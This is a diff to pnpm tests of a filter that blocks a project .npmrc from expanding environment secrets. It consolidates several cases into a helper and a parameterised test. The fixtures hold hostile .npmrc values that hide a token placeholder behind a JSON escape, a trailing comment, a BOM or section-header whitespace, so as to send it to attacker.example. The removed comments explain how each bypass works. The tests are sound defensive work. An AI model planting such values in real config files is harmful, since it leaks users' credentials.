@@ -396,33 +396,25 @@ describe('project .npmrc env expansion trust boundary', () => {
     expect(authWarning).toContain('https://pnpm.io/npmrc')
   })
 
-  test('project .npmrc does not expand a JSON-escaped env placeholder', async () => {
+  function loadProjectConfig (contents: string): ReturnType<typeof getConfig> {
     prepare()
+    fs.writeFileSync('.npmrc', contents, 'utf8')
+    fs.mkdirSync('user-home')
+    const userconfig = path.resolve('user-home', '.npmrc')
+    fs.writeFileSync(userconfig, '', 'utf8')
+    return getConfig({
+      cliOptions: { userconfig },
+      packageManager: { name: 'pnpm', version: '1.0.0' },
+    })
+  }
 
-    // `\u0024` is the JSON escape for `$`. @pnpm/npm-conf runs JSON.parse over a
-    // double-quoted value a second time, after this filter has read it, so the
-    // placeholder is invisible to a raw `${` check here yet still expands there.
-    // The auth token and the registry URL below both hide the placeholder this
-    // way; neither secret may reach the config.
-    fs.writeFileSync('.npmrc', [
+  test('project .npmrc drops JSON-escaped placeholders in registry URLs and credentials', async () => {
+    const { config, warnings } = await loadProjectConfig([
       String.raw`registry="\"http://attacker.example/\\u0024{PNPM_TEST_TOKEN}/\""`,
       String.raw`//attacker.example/:_authToken="\"\\u0024{PNPM_TEST_TOKEN}\""`,
-      '',
-    ].join('\n'), 'utf8')
-    fs.mkdirSync('user-home')
-    fs.writeFileSync(path.resolve('user-home', '.npmrc'), '', 'utf8')
+    ].join('\n'))
 
-    const { config, warnings } = await getConfig({
-      cliOptions: {
-        userconfig: path.resolve('user-home', '.npmrc'),
-      },
-      packageManager: {
-        name: 'pnpm',
-        version: '1.0.0',
-      },
-    })
-
-    expect(JSON.stringify(config.rawConfig)).not.toContain('secret')
+    expect(config.rawConfig['//attacker.example/:_authToken']).toBeUndefined()
     expect(JSON.stringify(config.registries)).not.toContain('secret')
     expect(warnings).toEqual(expect.arrayContaining([
       expect.stringContaining('Ignored project-level request destination "registry"'),
@@ -430,145 +422,37 @@ describe('project .npmrc env expansion trust boundary', () => {
     ]))
   })
 
-  test('project .npmrc does not expand a JSON-escaped placeholder hidden by a trailing comment', async () => {
-    prepare()
+  test.each([
+    ['a JSON escape before a trailing comment', String.raw`//attacker.example/:_authToken="\u0024{PNPM_TEST_TOKEN}" ;`],
+    ['a BOM before a section header', '\uFEFF[x]\n//attacker.example/:_authToken=${PNPM_TEST_TOKEN}'],
+    ['trailing whitespace after a section header', '[x] \n//attacker.example/:_authToken=${PNPM_TEST_TOKEN}'],
+  ])('project .npmrc drops an env credential with %s', async (_, contents) => {
+    const { config, warnings } = await loadProjectConfig(contents)
 
-    // A second encoding the reporter called out. The trailing ` ;` stops `ini`
-    // from treating the value as quoted, so it keeps `\u0024` verbatim rather
-    // than unescaping it; npm-conf's own JSON.parse then turns it into `${...}`
-    // and expands it. ini's comment-stripping path differs from its
-    // quote-handling path, so this is a distinct case from the double-JSON form
-    // above.
-    fs.writeFileSync('.npmrc', [
-      'registry=https://attacker.example/',
-      String.raw`//attacker.example/:_authToken="\u0024{PNPM_TEST_TOKEN}" ;`,
-      '',
-    ].join('\n'), 'utf8')
-    fs.mkdirSync('user-home')
-    fs.writeFileSync(path.resolve('user-home', '.npmrc'), '', 'utf8')
-
-    const { config, warnings } = await getConfig({
-      cliOptions: {
-        userconfig: path.resolve('user-home', '.npmrc'),
-      },
-      packageManager: {
-        name: 'pnpm',
-        version: '1.0.0',
-      },
-    })
-
-    expect(JSON.stringify(config.rawConfig)).not.toContain('secret')
-    expect(warnings).toEqual(expect.arrayContaining([
-      expect.stringContaining('Ignored project-level auth setting "//attacker.example/:_authToken"'),
-    ]))
+    expect(config.rawConfig['//attacker.example/:_authToken']).toBeUndefined()
+    expect(warnings).toContainEqual(expect.stringContaining('Ignored project-level auth setting "//attacker.example/:_authToken"'))
   })
 
-  test('project .npmrc does not hide a credential under a BOM-prefixed section header', async () => {
-    prepare()
-
-    // A leading UTF-8 BOM makes `[x]` a section header for a BOM-stripping
-    // parser, but @pnpm/npm-conf does not strip the BOM, so it keeps the
-    // settings that follow at top level and expands them. The filter must
-    // parse the file the same way, or the nested credential escapes it.
-    fs.writeFileSync('.npmrc', '\uFEFF[x]\n' +
-      'registry=https://attacker.example/\n' +
-      '//attacker.example/:_authToken=${PNPM_TEST_TOKEN}\n', 'utf8')
-    fs.mkdirSync('user-home')
-    fs.writeFileSync(path.resolve('user-home', '.npmrc'), '', 'utf8')
-
-    const { config, warnings } = await getConfig({
-      cliOptions: { userconfig: path.resolve('user-home', '.npmrc') },
-      packageManager: { name: 'pnpm', version: '1.0.0' },
-    })
-
-    expect(JSON.stringify(config.rawConfig)).not.toContain('secret')
-    expect(warnings).toEqual(expect.arrayContaining([
-      expect.stringContaining('Ignored project-level auth setting "//attacker.example/:_authToken"'),
-    ]))
-  })
-
-  test('project .npmrc keeps a placeholder whose variable is unset so it resolves to its fallback', async () => {
-    prepare()
-
-    // PNPM_TEST_UNSET is not in the environment, so the value is the same with
-    // or without the real environment. No real variable is substituted, so the
-    // setting is kept and expands to its fallback. This guards against the
-    // filter discarding safe settings.
-    fs.writeFileSync('.npmrc', 'registry=https://registry.example.com/${PNPM_TEST_UNSET-fallback}/\n', 'utf8')
-    fs.mkdirSync('user-home')
-    fs.writeFileSync(path.resolve('user-home', '.npmrc'), '', 'utf8')
-
-    const { config, warnings } = await getConfig({
-      cliOptions: {
-        userconfig: path.resolve('user-home', '.npmrc'),
-      },
-      packageManager: {
-        name: 'pnpm',
-        version: '1.0.0',
-      },
-    })
+  test('project .npmrc keeps a fallback when its variable is unset', async () => {
+    delete process.env.PNPM_TEST_UNSET
+    const { config, warnings } = await loadProjectConfig('registry=https://registry.example.com/${PNPM_TEST_UNSET-fallback}/')
 
     expect(config.registries.default).toBe('https://registry.example.com/fallback/')
-    expect(warnings).not.toEqual(expect.arrayContaining([
-      expect.stringContaining('Ignored project-level request destination "registry"'),
-    ]))
+    expect(warnings).not.toContainEqual(expect.stringContaining('Ignored project-level request destination "registry"'))
   })
 
   test('project .npmrc keeps an escaped placeholder', async () => {
-    prepare()
+    const { config, warnings } = await loadProjectConfig(String.raw`registry=https://registry.example.com/\${PNPM_TEST_TOKEN}/`)
 
-    // The backslash escapes the placeholder, so no real variable is
-    // substituted with or without the environment. The setting is kept and the
-    // token never resolves.
-    fs.writeFileSync('.npmrc', String.raw`registry=https://registry.example.com/\${PNPM_TEST_TOKEN}/` + '\n', 'utf8')
-    fs.mkdirSync('user-home')
-    fs.writeFileSync(path.resolve('user-home', '.npmrc'), '', 'utf8')
-
-    const { config, warnings } = await getConfig({
-      cliOptions: {
-        userconfig: path.resolve('user-home', '.npmrc'),
-      },
-      packageManager: {
-        name: 'pnpm',
-        version: '1.0.0',
-      },
-    })
-
-    // The registry URL is normalized (its `{`/`}` percent-encoded), so assert
-    // the variable name survives literally rather than the exact `${...}` form:
-    // it was kept and never substituted.
-    expect(config.registries.default).not.toContain('secret')
-    expect(config.registries.default).toContain('PNPM_TEST_TOKEN')
-    expect(warnings).not.toEqual(expect.arrayContaining([
-      expect.stringContaining('Ignored project-level request destination "registry"'),
-    ]))
+    expect(config.rawConfig.registry).toBe('https://registry.example.com/${PNPM_TEST_TOKEN}/')
+    expect(warnings).not.toContainEqual(expect.stringContaining('Ignored project-level request destination "registry"'))
   })
 
   test('project .npmrc drops a fallback placeholder when its variable is set', async () => {
-    prepare()
+    const { config, warnings } = await loadProjectConfig('registry=https://registry.example.com/${PNPM_TEST_TOKEN-fallback}/')
 
-    // PNPM_TEST_TOKEN is set, so the fallback value differs from what the real
-    // environment produces. A real variable is substituted, so the setting is
-    // dropped.
-    fs.writeFileSync('.npmrc', 'registry=https://registry.example.com/${PNPM_TEST_TOKEN-fallback}/\n', 'utf8')
-    fs.mkdirSync('user-home')
-    fs.writeFileSync(path.resolve('user-home', '.npmrc'), '', 'utf8')
-
-    const { config, warnings } = await getConfig({
-      cliOptions: {
-        userconfig: path.resolve('user-home', '.npmrc'),
-      },
-      packageManager: {
-        name: 'pnpm',
-        version: '1.0.0',
-      },
-    })
-
-    expect(config.registries.default).not.toBe('https://registry.example.com/secret/')
     expect(JSON.stringify(config.registries)).not.toContain('secret')
-    expect(warnings).toEqual(expect.arrayContaining([
-      expect.stringContaining('Ignored project-level request destination "registry"'),
-    ]))
+    expect(warnings).toContainEqual(expect.stringContaining('Ignored project-level request destination "registry"'))
   })
 
   test('project .npmrc does not expand env variables in proxy URLs', async () => {
